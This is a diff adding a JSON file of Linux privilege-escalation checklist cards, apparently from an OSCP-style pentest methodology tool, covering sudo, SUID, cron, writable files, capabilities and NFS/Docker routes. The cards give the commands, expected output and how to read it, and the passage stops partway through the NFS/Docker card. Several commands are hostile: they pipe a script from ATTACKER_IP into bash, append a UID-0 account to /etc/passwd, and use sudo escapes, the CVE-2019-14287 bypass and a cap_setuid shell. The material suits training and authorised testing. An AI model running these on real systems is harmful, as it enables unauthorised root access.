@@ -1,0 +1,2739 @@
+[
+ {
+  "id": "v3-sa-28",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Run LinPEAS / linux-smart-enumeration",
+  "description": "Automated enumeration catches things manual checks miss. Transfer LinPEAS to the target and review output carefully — highlighted items are most interesting.",
+  "commands": [
+   {
+    "cmd": "echo '=== SUDO ===' && sudo -l 2>/dev/null; echo '=== SUID ===' && find / -perm -4000 -type f 2>/dev/null; echo '=== CAPS ===' && getcap -r / 2>/dev/null; echo '=== CRON ===' && cat /etc/crontab 2>/dev/null; ls -la /etc/cron.d/ 2>/dev/null; echo '=== INTERNAL ===' && ss -tulnp 2>/dev/null | grep 127; echo '=== USERS ===' && grep sh$ /etc/passwd",
+    "explanation": "Run this first. It answers the four questions that solve most Linux boxes - sudo rules, SUID binaries, capabilities, cron, loopback listeners, real shell users - in about five seconds, before any script has finished"
+   },
+   {
+    "cmd": "python3 -m http.server 80",
+    "explanation": "[KALI] Serve the script directory over HTTP so the target can fetch it. Run it from the folder that actually holds linpeas.sh, for example cd /home/mark/evil && python3 -m http.server 80",
+    "note": "Port 80 needs root on Kali, or pick a high port and change the URL in the download command to match."
+   },
+   {
+    "cmd": "wget http://ATTACKER_IP/linpeas.sh -O /tmp/linpeas.sh && chmod +x /tmp/linpeas.sh && /tmp/linpeas.sh | tee /tmp/linpeas-output.txt",
+    "explanation": "Fetch LinPEAS to /tmp, run it, and keep the output in a file. The saved copy is the point: LinPEAS prints far more than fits in a scrollback buffer"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "linux-smart-enumeration",
+    "url": "https://github.com/diego-treitos/linux-smart-enumeration"
+   },
+   {
+    "label": "LinEnum",
+    "url": "https://github.com/rebootuser/LinEnum"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "OSCP Notes: Linux PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-linux-privesc-cheatsheet-a73a48eeed0e"
+   },
+   {
+    "label": "Linux PrivEsc: Automated Script",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-automated-script/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Get a full automated privilege-escalation enumeration pass running on the target while you read the five-second manual check yourself, so nothing obvious is missed and nothing waits on a tool.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target, interactive enough to run a script and read its output",
+    "need": "shell"
+   },
+   {
+    "text": "A writable directory on the target (/tmp, /dev/shm or /var/tmp) if you are saving output to a file"
+   },
+   {
+    "text": "linpeas.sh, lse.sh or whichever script you intend to use already sitting in the directory you serve from Kali"
+   }
+  ],
+  "expected": "The manual one-liner prints six labelled sections, some of them empty. LinPEAS prints a long banner-separated report, roughly 60-90 seconds of output, with findings colour-highlighted - red on yellow is what its authors consider a 95-percent-chance privesc, red is interesting, yellow is worth a look. The saved file holds the same text with the colour escape codes in it. lse.sh instead prints a compact tree of checks, each marked yes or no.",
+  "interpretation": "The script is a search tool, not an answer. Read it in a fixed order and ignore the rest: sudo rules, SUID and capabilities that are not standard, writable files that something privileged executes, cron and systemd timers, credentials in files, loopback-only listeners. Everything else in a LinPEAS run is context. Two specific traps. First, the colour highlighting is generated from pattern matches, so it both flags harmless things in red and prints real findings in plain white - a highlighted kernel version in particular is just a version-number comparison and proves nothing about exploitability. Second, piping the script straight into bash gives you no file to reread, and on a dumb reverse shell the output will scroll past unrecoverably; the tee version exists for that reason. If the download fails, the shell is too limited, or curl and wget are both absent, that is a transfer problem, not a clean result - the manual one-liner is your fallback and it needs nothing transferred. If the script runs and you genuinely cannot find a lead in it, go back to the per-vector cards and work them by hand rather than running a second script that checks the same things.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A concrete lead found - a sudo rule, an odd SUID binary, a writable script with a privileged owner, a credential - go to that vector's card and work it"
+   },
+   {
+    "set": "done_none",
+    "when": "The script completed and the manual check came back empty, and nothing in either points anywhere - COMPLETE as an automated pass, now work the cards by hand"
+   },
+   {
+    "set": "review",
+    "when": "The script died part way, the output is truncated, or the shell mangled it - the enumeration is untested, not clean"
+   },
+   {
+    "set": "blocked",
+    "when": "No way to transfer or run the script at all - no curl, no wget, no writable directory - run the manual one-liner instead and do not keep fighting the transfer"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "curl http://ATTACKER_IP/linpeas.sh | bash",
+    "explanation": null
+   },
+   {
+    "cmd": "curl http://ATTACKER_IP/lse.sh | bash",
+    "explanation": null
+   },
+   {
+    "cmd": "curl http://ATTACKER_IP/linpeas.sh | bash -s -- -a 2>&1 | tee linpeas.txt",
+    "explanation": null
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-29",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "SUID / SGID binaries",
+  "description": "Binaries with SUID run as the file owner (usually root). Cross-reference unusual SUID binaries with GTFOBins for exploitation.",
+  "commands": [
+   {
+    "cmd": "find / -perm -4000 -type f 2>/dev/null",
+    "explanation": "Every SUID file on the box. 2>/dev/null is doing real work here - without it the permission-denied noise buries the results"
+   },
+   {
+    "cmd": "find / -perm -2000 -type f 2>/dev/null",
+    "explanation": "The same sweep for SGID. Less often the way in, but it is the one people skip"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "Linux PrivEsc using SUID Binaries",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-suid-binaries/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether this host carries a SUID or SGID binary that is not part of the distribution, because that is the single most common intended privilege-escalation route.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "A plain list of absolute paths, typically 15 to 30 lines on a stock install: /usr/bin/sudo, /usr/bin/su, /usr/bin/passwd, /usr/bin/chfn, /usr/bin/chsh, /usr/bin/gpasswd, /usr/bin/newgrp, /usr/bin/mount, /usr/bin/umount, /usr/bin/pkexec, /usr/bin/fusermount, /usr/lib/dbus-1.0/dbus-daemon-launch-helper and similar. The SGID list is shorter and is mostly /usr/bin/wall, /usr/bin/write, /usr/bin/ssh-agent, /usr/bin/crontab and the mail binaries.",
+  "interpretation": "The job here is subtraction. The list above is the standard set and none of it is a finding on its own - a SUID passwd or mount is how the system is supposed to look. What you are hunting for is anything else: a binary under /usr/local/bin or /opt, something in a user's home directory, a binary with a product or hostname in its name, or a well-known interpreter or utility that has no business being SUID. Anything that is both SUID root and listed on GTFOBins is the box, and the shortcut is to check the names you do not recognise against GTFOBins before you check anything else. A custom binary with no GTFOBins entry is still the lead - run strings on it and look for a command invoked by a relative path, which you can hijack with PATH. Two cautions worth the seconds. SUID on a file owned by a non-root user gives you that user, not root, which can still be a useful lateral step, so read the owner column rather than assuming root. And pkexec is standard, so its presence is not a finding, but it is also the binary PwnKit abuses - that is a patch-level question, not a misconfiguration, and it belongs on the kernel and known-exploit card. An empty or entirely standard list is a real result: the way up is somewhere else.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A non-standard SUID or SGID binary found - check it on GTFOBins, and run strings on it if it is custom"
+   },
+   {
+    "set": "done_none",
+    "when": "The sweep ran cleanly and every entry is part of the distribution - COMPLETE, this is not the route on this box"
+   },
+   {
+    "set": "review",
+    "when": "find was killed, the filesystem is huge or mounted read-only in odd places, or you only ran the filtered version - rerun the unfiltered sweep before trusting it"
+   },
+   {
+    "set": "blocked",
+    "when": "find is not present or the shell cannot run it - use the LinPEAS card or read /proc/mounts and search the obvious directories by hand"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "find / -perm -4000 -type f -exec ls -la {} \\; 2>/dev/null",
+    "explanation": "Same list with owner, group and mode, so you can see which binaries are SUID root as opposed to SUID some service account"
+   },
+   {
+    "cmd": "find / -perm -4000 ! -path '/usr/lib/*' ! -path '/snap/*' -type f 2>/dev/null",
+    "explanation": "The same sweep with two noisy path trees dropped, which shortens the list on a desktop-flavoured install",
+    "note": "The exclusions are a convenience, not a safe filter - a planted binary under /usr/lib or /snap would be hidden by this. Run the unfiltered version too."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-30",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Sudo permissions",
+  "description": "sudo -l is one of the first things to check. GTFOBins lists exploitation techniques for hundreds of binaries. Look for NOPASSWD entries.",
+  "commands": [
+   {
+    "cmd": "sudo -l",
+    "explanation": "The first command to run after id. Read the whole output, not just the NOPASSWD lines"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "Linux PrivEsc: Abusing SUDO",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-exploiting-sudo-rights/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish exactly what this account is permitted to run through sudo, and whether any of it converts into a root shell.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "This account's password, unless the rule is NOPASSWD. On a shell obtained through a web exploit you usually do not have it, and sudo -l will simply prompt"
+   }
+  ],
+  "expected": "Either a block beginning \"User <name> may run the following commands on <host>:\" followed by one or more rule lines, or \"Sorry, user <name> may not run sudo on <host>.\", or a password prompt. The rule lines show the run-as user in brackets, any tags such as NOPASSWD:, and the permitted command paths. Matching Defaults entries, including env_keep and secure_path, are printed above the rules.",
+  "interpretation": "Three outcomes, three different meanings, and people confuse them. A password prompt means sudo works and you do not know the password - that is not a no-findings result, it is untested, and it is worth retrying the moment you recover any password for this user. \"may not run sudo\" is a clean negative. A rule list is the finding. When you have rules, read them precisely. The run-as user matters: (ALL) or (root) is what you want, while a rule permitting another service account is a lateral move rather than root. NOPASSWD means you need nothing else. A full path with no arguments usually means GTFOBins will have a one-liner. Two things that genuinely block you and look like they should not: a rule that pins the arguments, for instance permitting only /usr/bin/systemctl restart apache2, cannot be turned into a shell by appending your own flags, and a wildcard in the middle of a path is often the real bug instead. A rule on a shell script rather than a binary is usually the intended route - read the script, because what it calls, and whether it calls it by a relative path, is where the hole is. Do not forget the Defaults lines: env_keep entries, especially LD_PRELOAD and PYTHONPATH, are findings in their own right, and secure_path being present is what stops a PATH hijack from working through sudo.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "One or more sudo rules listed - check each permitted binary on GTFOBins and read any script it points at"
+   },
+   {
+    "set": "done_none",
+    "when": "sudo ran and reported that this user may not run sudo here - COMPLETE, the route is elsewhere"
+   },
+   {
+    "set": "review",
+    "when": "sudo prompted for a password you do not have, or rules exist but every one has pinned arguments - retry when you find a password, and read the pinned commands for wildcards"
+   },
+   {
+    "set": "blocked",
+    "when": "sudo is not installed, or the shell has no TTY so sudo refuses to run at all - upgrade to a PTY, then retry"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "sudo -u '<user>' '<command>'",
+    "explanation": "Run an allowed command as the user the rule names. Substitute the user and command from your sudo -l output",
+    "note": "<user> and <command> are placeholders - fill them from your own sudo -l output, not from this line."
+   },
+   {
+    "cmd": "sudo /usr/bin/find . -exec /bin/sh \\; -quit",
+    "explanation": "GTFOBins route for find: -exec runs the shell with sudo's privileges, and -quit stops after the first match",
+    "note": "Only works if sudo -l actually lists find. If the rule pins arguments, this exact invocation will be refused."
+   },
+   {
+    "cmd": "sudo /usr/bin/vim -c ':!/bin/bash'",
+    "explanation": "GTFOBins route for vim: -c runs an ex command at startup, and :! shells out",
+    "note": "Only works if sudo -l lists vim (or vi, vim.basic, rvim). On a dumb reverse shell vim will fight you - get a PTY first."
+   },
+   {
+    "cmd": "sudo LD_PRELOAD=/tmp/pe.so '<allowed_command>'",
+    "explanation": "Only relevant when sudo -l shows env_keep+=LD_PRELOAD. Compile a shared library whose constructor drops a root shell, point LD_PRELOAD at it, and run any permitted command",
+    "note": "Needs env_keep+=LD_PRELOAD in the output and a compiler or a transferred .so. Without that line in sudo -l this does nothing at all."
+   },
+   {
+    "cmd": "sudo -u#-1 /bin/bash",
+    "explanation": "CVE-2019-14287. On sudo before 1.8.28, a rule that permits running as any user EXCEPT root can be turned into root by asking for UID -1",
+    "note": "Needs sudo older than 1.8.28 AND a rule of the (ALL, !root) shape. Check the version with sudo -V before spending time here."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-31",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Cron jobs & scheduled tasks",
+  "description": "Cron jobs running as root that reference writable scripts or use wildcards are easy privesc vectors.",
+  "commands": [
+   {
+    "cmd": "cat /etc/crontab",
+    "explanation": "The system crontab, which is the one that names the user each job runs as"
+   },
+   {
+    "cmd": "ls -la /etc/cron.*",
+    "explanation": "The cron drop-in directories - cron.d plus hourly, daily, weekly and monthly. You are reading the permissions column as much as the filenames"
+   },
+   {
+    "cmd": "crontab -l",
+    "explanation": "Your own user's crontab, which lives elsewhere and does not appear in /etc/crontab"
+   },
+   {
+    "cmd": "find / -writable -path '*/cron*' 2>/dev/null",
+    "explanation": "Anything cron-related you can write to. A hit here is immediate root if the job runs as root"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "pspy",
+    "url": "https://github.com/DominicBreuker/pspy"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: Linux PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-linux-privesc-cheatsheet-a73a48eeed0e"
+   },
+   {
+    "label": "Linux PrivEsc: Exploiting Cronjobs",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-by-exploiting-cron-jobs/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether anything scheduled on this box runs as root and touches a file, directory or wildcard you can control.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "/etc/crontab shows the PATH and SHELL assignments followed by schedule lines with a user field, for example \"*/5 * * * * root /usr/local/bin/backup.sh\". The directory listing shows file modes and owners for each drop-in. crontab -l prints your jobs or \"no crontab for <user>\". The writable sweep prints paths or nothing. The log greps print CMD lines naming the user and the command each run.",
+  "interpretation": "A cron job is only a finding if two things are true at once: it runs as a user you are not, and some part of what it executes is under your control. Work out the second part explicitly - you need write access to the script itself, or to the directory containing it so you can replace it, or a wildcard in the command that lets you pass flags through a filename. A root job calling a script in /usr/local/bin that you cannot write is nothing. The PATH line at the top of /etc/crontab is easy to skip and often the actual bug: if a job calls a command by bare name and any directory in that PATH is writable by you, you own the job. Note that writability can come from the directory rather than the file, so check both. Two time-wasters. The writable sweep matches on path patterns, so it will turn up things like your own /var/spool/cron entry or unrelated files with cron in the name - confirm each hit with ls -la before getting excited. And an empty crontab is weak evidence: systemd timers schedule work too and have their own card, and a job can be registered in a user crontab you cannot read, which is exactly what the log greps and pspy are for. If you suspect something is firing but cannot see it, do not keep re-reading crontab - run pspy and watch.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A scheduled job runs as another user and you can write the script, its directory, a PATH entry it relies on, or feed it a wildcard - take it to the wildcard-injection or writable-file card"
+   },
+   {
+    "set": "done_none",
+    "when": "Everything read cleanly, the jobs are distribution defaults and nothing they touch is writable by you - COMPLETE, check systemd timers next"
+   },
+   {
+    "set": "review",
+    "when": "The log files were unreadable, or output suggests something is running that you cannot locate in any crontab - run pspy before concluding"
+   },
+   {
+    "set": "blocked",
+    "when": "/etc/crontab and the cron directories are all unreadable - go via pspy and the process list instead"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "cat /var/log/syslog 2>/dev/null | grep -i cron | tail -20",
+    "explanation": "Cron execution lines in syslog, which reveal jobs that are scheduled somewhere you have not looked",
+    "note": "/var/log/syslog is Debian and Ubuntu. On RHEL-family systems look in /var/log/cron instead, and expect this to be unreadable unless you are in a log-reading group."
+   },
+   {
+    "cmd": "grep -r 'CRON' /var/log/ 2>/dev/null | tail -20",
+    "explanation": "The same idea across every readable file in /var/log, for distributions that log cron elsewhere or rotate syslog away"
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-32",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Writable files, PATH hijacking & /etc/passwd",
+  "description": "If you can write to a file root executes, or to /etc/passwd, or to directories in root's PATH, you can escalate.",
+  "commands": [
+   {
+    "cmd": "ls -la /etc/passwd",
+    "explanation": "The one-second check. /etc/passwd should be root-owned and mode 644, and anything else is the box"
+   },
+   {
+    "cmd": "echo $PATH",
+    "explanation": "Your PATH, read left to right. A writable directory ahead of /usr/bin means any privileged process that calls a command by bare name is hijackable"
+   },
+   {
+    "cmd": "find / -writable -type f 2>/dev/null | grep -v proc",
+    "explanation": "Every file you can write to, with /proc filtered out. Expect a long list - the point is to spot the privileged ones in it"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "Linux PrivEsc using PATH Variable",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-path-variable/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether you can write to something privileged - /etc/passwd, a file root executes, or a directory that comes early in root's PATH.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "Know which account you are first, with id - every answer here is relative to your UID and groups",
+    "need": "shell"
+   }
+  ],
+  "expected": "ls shows a line like -rw-r--r-- 1 root root 2847 /etc/passwd. echo $PATH prints a colon-separated list, typically /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games. The writable sweep prints a long list dominated by paths under your own home directory, /tmp, /var/tmp, /dev/shm and /run/user/<uid>.",
+  "interpretation": "Be precise about what -writable means: it reports what your current UID and groups can write, not what is world-writable, so the list is already personalised and a short list is not reassurance. Read it by subtraction. Your home directory, /tmp, /var/tmp, /dev/shm and your own runtime directory are expected and are not findings. What matters is a writable file outside those - a script under /opt or /usr/local/bin, a web application file served by root, a .service or .timer unit, anything under /etc. Equally important is a writable directory, which lets you replace a file you cannot edit, so do not stop at files. /etc/passwd writable is the clearest single win on this card and it takes one command to rule out. The subtler version is /etc/shadow being readable, which is a different card. For PATH, the question is not whether your PATH has a writable entry - you can set your own PATH to anything - but whether a privileged process will use one. That means a relative-path call inside a SUID binary or a root cron job, or sudo without secure_path. Checking your own PATH is still worth the second because an early writable entry on a shared box sometimes catches an administrator's interactive session. The usual waste of time here is reading the entire writable-file list; grep it for /etc, /opt, /usr and /var/www and move on.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "/etc/passwd writable, or a writable file or directory that something privileged executes or loads - exploit it on this card or the relevant vector card"
+   },
+   {
+    "set": "done_none",
+    "when": "Commands ran cleanly, /etc/passwd is 644 root-owned, and everything writable is in your own home, /tmp or /dev/shm - COMPLETE, no write-based route"
+   },
+   {
+    "set": "review",
+    "when": "The writable list is too long to triage, or a hit is ambiguous - ls -la the candidates and confirm who runs them before calling it either way"
+   },
+   {
+    "set": "blocked",
+    "when": "find cannot run, or the filesystem is mounted read-only so nothing is writable by anyone - note it and move to another vector"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "openssl passwd -1 password123",
+    "explanation": "Produce an MD5-crypt hash in the shape /etc/passwd accepts, to paste into the injected line",
+    "note": "Not every system still accepts an MD5-crypt hash from its login stack. If su rejects it, the hash format is the first thing to suspect."
+   },
+   {
+    "cmd": "echo 'hacker:$1$xyz$hash:0:0:root:/root:/bin/bash' >> /etc/passwd",
+    "explanation": "Append a UID 0 account to a writable /etc/passwd. Replace the hash field with the one you just generated, then su to the new user",
+    "note": "This edits a live system file. The line as written carries a placeholder hash, so substitute the real one or the account will have no usable password. Back the file up first, and note that this is loud and irreversible if you fumble the redirect - a single > instead of >> truncates /etc/passwd and breaks the box."
+   },
+   {
+    "cmd": "echo '/bin/bash' > /tmp/service && chmod +x /tmp/service && export PATH=/tmp:$PATH",
+    "explanation": "PATH hijacking by hand: drop a fake binary named after whatever the privileged process calls, make it executable, and put its directory first in PATH",
+    "note": "Exporting PATH in your own shell only affects processes you start. It escalates nothing by itself - it matters when a SUID binary or a root cron job inherits a PATH you control, or when sudo has no secure_path."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-33",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Capabilities, kernel exploits & LD_PRELOAD",
+  "description": "Capabilities grant specific root privileges without SUID. Also check kernel version for known exploits (DirtyPipe, PwnKit). LD_PRELOAD in sudo env = instant root.",
+  "commands": [
+   {
+    "cmd": "getcap -r / 2>/dev/null",
+    "explanation": "Every file on the box with capabilities attached. Short output, high value, and it is the check people forget"
+   },
+   {
+    "cmd": "uname -a",
+    "explanation": "Kernel release, architecture and build date in one line. Write it down - you need the exact string, not an approximation"
+   },
+   {
+    "cmd": "cat /etc/os-release",
+    "explanation": "Distribution and release. This is what decides whether a public exploit for 'this kernel version' actually applies"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "linux-exploit-suggester",
+    "url": "https://github.com/The-Z-Labs/linux-exploit-suggester"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: Linux PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-linux-privesc-cheatsheet-a73a48eeed0e"
+   },
+   {
+    "label": "Linux PrivEsc using Capabilities",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-capabilities/"
+   },
+   {
+    "label": "Linux PrivEsc using LD_PRELOAD",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-ld_preload/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Record the kernel and distribution version, and find out whether any binary carries a Linux capability that hands you root without being SUID.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "getcap prints one line per file, in the form /usr/bin/ping cap_net_raw=ep, and on many modern installs it prints nothing at all. uname -a prints a single line such as Linux target 5.4.0-109-generic #123-Ubuntu SMP ... x86_64 GNU/Linux. /etc/os-release prints NAME, VERSION, ID and VERSION_ID key-value lines.",
+  "interpretation": "Capabilities first, because they are cheap and unambiguous. An empty getcap run is a genuine complete result, but an empty run because getcap is not on your PATH is not - the error message is command not found, and the fix is the fully qualified path, so tell those two apart before you record anything. When you do get lines, read the capability name and ignore the rest: cap_net_raw on ping and cap_net_bind_service on a web server are normal. cap_setuid on an interpreter such as python3, perl, node or ruby is root in one line. cap_dac_read_search lets you read any file on the box, which means /etc/shadow and root's SSH keys even though you cannot become root directly. cap_dac_override lets you write any file. The =ep suffix is what makes a capability effective; a capability present but not effective will not do what you expect. Now the version strings, and this is where exam time goes to die. uname and os-release are enumeration, not a plan. A kernel inside the published range of a public exploit is necessary but nowhere near sufficient: distributions backport fixes while leaving the version string untouched, so a 5.4.0-109 kernel may well be patched against everything you find for 5.4. Kernel exploits are the last resort - they can and do panic the box, costing you a revert and any unsaved state - so record the version here, work every configuration vector first, and only come back to the kernel card when those are genuinely exhausted. The LD_PRELOAD route mentioned alongside this is not a kernel issue at all: it depends on sudo being configured with env_keep+=LD_PRELOAD, which you confirm on the sudo card, and it does nothing without that line.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A dangerous capability found - cap_setuid, cap_dac_override or cap_dac_read_search on something you can run - go to the capabilities card and use it"
+   },
+   {
+    "set": "done_none",
+    "when": "getcap ran and returned nothing or only the standard network capabilities, and the versions are recorded - COMPLETE as a capability check"
+   },
+   {
+    "set": "review",
+    "when": "getcap was not found on PATH, or returned nothing while running as an unprivileged user over a restricted shell - retry with the full path before recording a negative"
+   },
+   {
+    "set": "blocked",
+    "when": "getcap is genuinely absent from the system - note it, rely on the SUID sweep and LinPEAS, and do not treat it as cleared"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "python3 -c 'import os;os.setuid(0);os.system(\"/bin/bash\")'",
+    "explanation": "What you run once you know python3 carries cap_setuid: set UID 0, then exec a shell",
+    "note": "Only works where getcap has already shown cap_setuid on that interpreter. Run on its own it is a harmless no-op that fails with an operation-not-permitted error."
+   },
+   {
+    "cmd": "/usr/sbin/getcap -r / 2>/dev/null | grep -E 'cap_setuid|cap_setgid|cap_dac_override|cap_dac_read_search'",
+    "explanation": "The same capability sweep narrowed to the four that matter, using the full path for shells where getcap is not on PATH",
+    "note": "getcap lives in /sbin or /usr/sbin, which is often missing from a non-login shell's PATH - that is why this one is fully qualified. If the unqualified version said command not found, this is the retry."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-34",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "NFS no_root_squash & Docker/LXD escape",
+  "description": "NFS shares with no_root_squash let you create SUID binaries as root from your attacker machine. Docker/LXD group membership = trivial root.",
+  "commands": [
+   {
+    "cmd": "cat /etc/exports",
+    "explanation": "The export table. You are looking for no_root_squash on a share you can reach, and for the export path and the client range it is offered to"
+   },
+   {
+    "cmd": "id | grep -E 'docker|lxd|lxc'",
+    "explanation": "Whether your account is in docker, lxd or lxc. Any of the three is effectively root on this host"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "CDK container escape",
+    "url": "https://github.com/cdk-team/CDK"
+   },
+   {
+    "label": "deepce (Docker enum/escape)",
+    "url": "https://github.com/stealthcopter/deepce"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/linux-privilege-escalation-for-oscp-and-beyond-cheat-sheet-24fb9fe13058"
+   },
+   {
+    "label": "Linux PrivEsc: Misconfigured NFS",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-misconfigured-nfs/"
+   },
+   {
+    "label": "Docker Privilege Escalation",
+    "url": "https://www.hackingarticles.in/docker-privilege-escalation/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Decide whether this box offers a container or NFS route to root: membership of the docker, lxd or lxc group, or an NFS export shared without root squashing.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "For the NFS route: an export you can reach from Kali, and root on Kali to mount it and set the SUID bit",
+    "need": "shell"
+   },
+   {
+    "text": "For the container route: the docker or lxd service actually running, not merely installed"
+   }
